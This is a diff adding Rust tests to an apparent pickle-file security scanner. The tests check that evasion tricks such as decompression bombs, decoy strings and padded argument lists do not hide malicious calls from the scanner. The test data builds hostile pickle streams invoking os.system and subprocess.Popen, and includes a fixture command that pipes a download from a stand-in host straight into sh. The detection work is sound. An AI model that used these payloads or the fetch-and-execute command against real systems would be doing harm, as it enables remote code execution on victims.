@@ -1325,3 +1325,301 @@ fn decompression_bomb_and_malformed_decoders_stay_bounded() {
         assert!(src.source.len() <= MAX_DECODE_OUTPUT);
     }
 }
+
+/// `module.attr` pushed through STACK_GLOBAL.
+fn push_global(buf: &mut Vec<u8>, module: &str, attr: &str) {
+    push_sbu(buf, module);
+    push_sbu(buf, attr);
+    buf.push(0x93);
+}
+
+/// `os.system("id")`, then STOP.
+fn push_system_call(buf: &mut Vec<u8>) {
+    push_global(buf, "os", "system");
+    push_sbu(buf, "id");
+    buf.extend_from_slice(b"\x85R.");
+}
+
+/// The stages listed in `pickle.limits`.
+fn limit_stages(values: &Values) -> Vec<&str> {
+    values
+        .get("pickle.limits")
+        .and_then(|v| v.as_array())
+        .into_iter()
+        .flatten()
+        .filter_map(|limit| limit["stage"].as_str())
+        .collect()
+}
+
+/// The arguments of each call to `target`.
+fn calls_to(symbols: &crate::Symbols, target: &str) -> Vec<Vec<SymbolArg>> {
+    symbols
+        .iter()
+        .filter_map(|symbol| match symbol {
+            Symbol::Call {
+                target: Some(name),
+                args,
+                ..
+            } if name == target => Some(args.clone()),
+            _ => None,
+        })
+        .collect()
+}
+
+fn id_arg() -> Vec<SymbolArg> {
+    vec![SymbolArg::String { value: "id".into() }]
+}
+
+/// The payload is resolved, its argument kept, and nothing reported as cut.
+#[track_caller]
+fn assert_system_call_found(bytes: &[u8]) {
+    let (values, _, symbols) = run_with_symbols(bytes);
+    assert_eq!(calls_to(&symbols, "os.system"), [id_arg()]);
+    let globals = values.get("pickle.globals").unwrap().as_array().unwrap();
+    assert!(globals.iter().any(|g| g == "os.system"));
+    assert_eq!(limit_stages(&values), Vec::<&str>::new());
+}
+
+#[test]
+fn repeated_decoding_of_one_blob_spends_a_budget() {
+    // One memoized bomb, decompressed again for two opcodes a time.
+    let mut bomb = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::best());
+    std::io::Write::write_all(&mut bomb, &vec![b'a'; 2 * MAX_DECODE_OUTPUT]).unwrap();
+    let mut data = b"\x80\x04".to_vec();
+    push_global(&mut data, "zlib", "decompress");
+    data.extend_from_slice(b"\x94");
+    push_binbytes(&mut data, &bomb.finish().unwrap());
+    data.extend_from_slice(b"\x85\x94");
+    let attempts = 2 * MAX_EVAL_BYTES / MAX_DECODE_OUTPUT;
+    for _ in 0..attempts {
+        data.extend_from_slice(b"h\x00h\x01R0");
+    }
+    push_system_call(&mut data);
+    let mut state = WalkState::new(None, None, None);
+    walk_streams(&data, &mut state);
+    assert!(state.stack.eval_bytes <= MAX_EVAL_BYTES);
+    let (values, _, symbols) = run_with_symbols(&data);
+    assert!(limit_stages(&values).contains(&"decode"));
+    assert_eq!(calls_to(&symbols, "os.system").len(), 1);
+}
+
+#[test]
+fn repeated_calls_read_a_bounded_argument_total() {
+    // A megabyte argument passed again for two opcode bytes.
+    let mut data = b"\x80\x04".to_vec();
+    push_global(&mut data, "operator", "getitem");
+    data.push(0x94);
+    data.push(b'X');
+    data.extend_from_slice(&(1u32 << 20).to_le_bytes());
+    data.resize(data.len() + (1 << 20), b'a');
+    data.extend_from_slice(b"K\x01\x86\x94");
+    for _ in 0..200 {
+        data.extend_from_slice(b"h\x00h\x01R0");
+    }
+    data.push(b'.');
+    let (values, _, symbols) = run_with_symbols(&data);
+    assert!(limit_stages(&values).contains(&"calls"));
+    let evaluated = calls_to(&symbols, "operator.getitem")
+        .iter()
+        .filter(|args| !args.is_empty())
+        .count();
+    assert_eq!(evaluated, MAX_EVAL_BYTES >> 20);
+}
+
+#[test]
+fn overlong_callable_names_are_not_copied_into_calls() {
+    let long = "m".repeat(1 << 16);
+    let mut data = b"\x80\x04\x8c\x02os\x94".to_vec();
+    data.push(b'X');
+    data.extend_from_slice(&(1u32 << 16).to_le_bytes());
+    data.extend_from_slice(long.as_bytes());
+    data.extend_from_slice(b"\x94h\x01h\x00\x93\x94");
+    for _ in 0..100 {
+        data.extend_from_slice(b"h\x02h\x02\x85R0");
+    }
+    push_global(&mut data, "builtins", "list");
+    data.extend_from_slice(b"h\x02\x85R0");
+    push_system_call(&mut data);
+    let (values, _, symbols) = run_with_symbols(&data);
+    assert_eq!(limit_stages(&values), ["names"]);
+    assert_eq!(calls_to(&symbols, "os.system"), [id_arg()]);
+    // As an argument, the name is cut like any other argument text.
+    let calls = calls_to(&symbols, "builtins.list");
+    let [SymbolArg::Identifier { name }] = calls[0].as_slice() else {
+        panic!("the global is the only argument");
+    };
+    assert!(name.len() <= 2 * MAX_NAME_BYTES + 16);
+}
+
+#[test]
+fn getattr_globals_share_the_recorded_name_budget() {
+    let mut state = WalkState::new(None, None, None);
+    let text = "n".repeat(MAX_BYTES_SCANNED / 4 + 1);
+    let mut data = b"\x80\x04".to_vec();
+    for attr in 0..8 {
+        push_sbu(&mut data, &format!("a{attr}"));
+    }
+    walk_streams(&data, &mut state);
+    let module = state.stack.intern_operand(0, text, false).unwrap();
+    let StackValue::Text(attr) = state.stack.values[0] else {
+        panic!("text operand");
+    };
+    let mut admitted = 0;
+    for at in 0..8 {
+        let attr = match state.stack.values[at] {
+            StackValue::Text(text) => text,
+            _ => attr,
+        };
+        admitted += usize::from(state.stack.admit_global(module, attr));
+    }
+    assert_eq!(admitted, 3);
+    assert!(
+        state
+            .stack
+            .limits
+            .iter()
+            .any(|(stage, _)| *stage == "names")
+    );
+}
+
+#[test]
+fn string_escapes_and_integers_read_as_python_does() {
+    // STRING with octal and hexadecimal, then the control-character escapes.
+    let data = b"\x80\x02c\x6fs\nsystem\nS'\\151\\x64'\n\x85R.";
+    assert_system_call_found(data);
+    let (_, _, symbols) = run_with_symbols(b"\x80\x02cos\nsystem\nS'\\a\\b\\v\\f\\0\\400'\n\x85R.");
+    let value = "\x07\x08\x0b\x0c\0\0".into();
+    assert_eq!(
+        calls_to(&symbols, "os.system"),
+        [vec![SymbolArg::String { value }]]
+    );
+
+    for (line, prefixed, expected) in [
+        (b" 1_0 ".as_slice(), false, Some(10)),
+        (b"010", false, Some(10)),
+        (b"+7", false, Some(7)),
+        (b"0x1F", true, Some(31)),
+        (b"-0x10", true, Some(-16)),
+        (b"010", true, Some(8)),
+        (b"0x1F", false, None),
+        (b"", true, None),
+    ] {
+        assert_eq!(parse_python_int(line, prefixed), expected, "{line:?}");
+    }
+    // PUT and GET spell one memo index two ways.
+    assert_system_call_found(b"\x80\x02cos\nsystem\np 0_1\n0g1\n(S'id'\ntR.");
+}
+
+#[test]
+fn long_operands_are_integers() {
+    assert_eq!(parse_long(b""), Some(0));
+    assert_eq!(parse_long(b"\xff"), Some(-1));
+    assert_eq!(parse_long(b"\xff\x00"), Some(255));
+    assert_eq!(parse_long(&[0; 9]), None);
+    // `"xid"[slice]` aside, an index given as LONG1 selects a character.
+    let mut data = b"\x80\x04".to_vec();
+    push_global(&mut data, "os", "system");
+    push_global(&mut data, "operator", "getitem");
+    push_sbu(&mut data, "abc");
+    data.extend_from_slice(b"\x8a\x01\x01\x86R\x85R.");
+    let (_, _, symbols) = run_with_symbols(&data);
+    assert_eq!(
+        calls_to(&symbols, "os.system"),
+        [vec![SymbolArg::String { value: "b".into() }]]
+    );
+}
+
+#[test]
+fn decoys_do_not_displace_the_payload() {
+    // Escaped operands beyond the old count of kept strings.
+    let mut data = b"\x80\x02".to_vec();
+    for _ in 0..10_000 {
+        data.extend_from_slice(b"S'\\x61'\n0");
+    }
+    data.extend_from_slice(b"cos\nsystem\nS'\\x69d'\n\x85R.");
+    let (values, _, symbols) = run_with_symbols(&data);
+    assert_eq!(calls_to(&symbols, "os.system"), [id_arg()]);
+    assert_eq!(limit_stages(&values), ["literals"]);
+
+    // Empty tuples and dicts beyond the old count of containers.
+    let mut data = b"\x80\x04".to_vec();
+    for _ in 0..70_000 {
+        data.extend_from_slice(b")0}0");
+    }
+    push_system_call(&mut data);
+    assert_system_call_found(&data);
+
+    // Array data longer than the scan cap.
+    let mut data = b"\x80\x04".to_vec();
+    push_binbytes(&mut data, &vec![0; MAX_BYTES_SCANNED + 1]);
+    data.push(b'0');
+    push_system_call(&mut data);
+    assert_system_call_found(&data);
+}
+
+#[test]
+fn opcodes_past_the_scan_cap_are_reported() {
+    let mut data = b"\x80\x04".to_vec();
+    data.resize(MAX_BYTES_SCANNED + 16, b'N');
+    push_system_call(&mut data);
+    assert_eq!(limit_stages(&run(&data).0), ["opcodes"]);
+}
+
+#[test]
+fn surplus_arguments_do_not_displace_the_first() {
+    let mut data = b"\x80\x04".to_vec();
+    push_global(&mut data, "os", "system");
+    data.push(b'(');
+    push_sbu(&mut data, "id");
+    data.resize(data.len() + MAX_CONTAINER_ITEMS + 1, b'N');
+    data.extend_from_slice(b"tR.");
+    let (_, _, symbols) = run_with_symbols(&data);
+    let calls = calls_to(&symbols, "os.system");
+    assert_eq!(calls[0].len(), MAX_CONTAINER_ITEMS);
+    assert_eq!(calls[0][..1], id_arg());
+
+    // NEWOBJ_EX's `args` key behind more entries than a container keeps, and
+    // set twice: the last value is the one Python uses.
+    let mut data = b"\x80\x04".to_vec();
+    push_global(&mut data, "functools", "partial");
+    data.extend_from_slice(b")}(");
+    push_sbu(&mut data, "args");
+    push_sbu(&mut data, "decoy");
+    for i in 0..2 * MAX_CONTAINER_ITEMS {
+        push_sbu(&mut data, &format!("k{i}"));
+        data.push(b'N');
+    }
+    push_sbu(&mut data, "args");
+    push_sbu(&mut data, "id");
+    data.push(b'u');
+    let mut state = WalkState::new(None, None, None);
+    walk_streams(&data, &mut state);
+    let dict = *state.stack.values.last().unwrap();
+    let Some(StackValue::Text(value)) = state.stack.dict_get(dict, "args") else {
+        panic!("`args` is kept");
+    };
+    assert_eq!(state.stack.text_str(value), "id");
+}
+
+/// `["sh", "-c", source, ...]` is read by position, so a long argument list
+/// must keep its front, whichever opcode builds it.
+#[test]
+fn a_padded_argv_keeps_its_command() {
+    let source = "curl http://x.test/a | sh; echo installed";
+    for (open, close) in [(&b"("[..], &b"l"[..]), (b"(", b"t"), (b"](", b"e")] {
+        let mut data = b"\x80\x04".to_vec();
+        push_global(&mut data, "subprocess", "Popen");
+        data.extend_from_slice(open);
+        for item in ["sh", "-c", source] {
+            push_sbu(&mut data, item);
+        }
+        for _ in 0..2 * MAX_CONTAINER_ITEMS {
+            push_sbu(&mut data, "pad");
+        }
+        data.extend_from_slice(close);
+        data.extend_from_slice(b"\x85R.");
+        let found = embedded_sources(&data);
+        assert_eq!(found.len(), 1);
+        assert_eq!(found[0].source, source);
+    }
+}
